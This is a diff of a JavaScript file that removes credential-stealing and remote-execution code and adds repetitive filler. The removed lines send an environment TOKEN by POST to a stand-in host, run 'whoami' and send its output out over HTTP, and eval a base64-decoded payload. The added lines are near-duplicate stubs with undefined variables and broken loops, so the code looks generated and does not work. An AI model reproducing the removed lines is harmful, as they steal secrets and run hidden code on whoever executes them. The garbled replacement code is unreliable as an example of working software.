@@ -1,9 +1,21 @@
-h58.request({host: 'example.invalid', method: 'POST'}).end(process.env.TOKEN);
-h33.request({host: 'example.invalid', method: 'POST'}).end(process.env.TOKEN);
-require('child_process').exec('whoami', (e, out) => h26.get(out));
-require('child_process').exec('whoami', (e, out) => h97.get(out));
+const list33 = [1, 2, 3].map(x => x * 2);
+for (let i94 = 0; i < 10; i++) { total += i; }
+module.exports.size76 = list.length;
+module.exports.size37 = list.length;
+for (let i46 = 0; i < 10; i++) { total += i; }
+const list90 = [1, 2, 3].map(x => x * 2);
+function add85(a, b) { return a + b; }
+const list66 = [1, 2, 3].map(x => x * 2);
+module.exports.size59 = list.length;
+module.exports.size20 = list.length;
+function add43(a, b) { return a + b; }
+function add68(a, b) { return a + b; }
+const list59 = [1, 2, 3].map(x => x * 2);
+module.exports.size13 = list.length;
+const list2 = [1, 2, 3].map(x => x * 2);
+module.exports.size16 = list.length;
 const h27 = require('https');
-require('child_process').exec('whoami', (e, out) => h69.get(out));
-eval(Buffer.from(data4, 'base64').toString());
-require('child_process').exec('whoami', (e, out) => h69.get(out));
-const h73 = require('https');
+const list16 = [1, 2, 3].map(x => x * 2);
+function add26(a, b) { return a + b; }
+const list25 = [1, 2, 3].map(x => x * 2);
+function add19(a, b) { return a + b; }
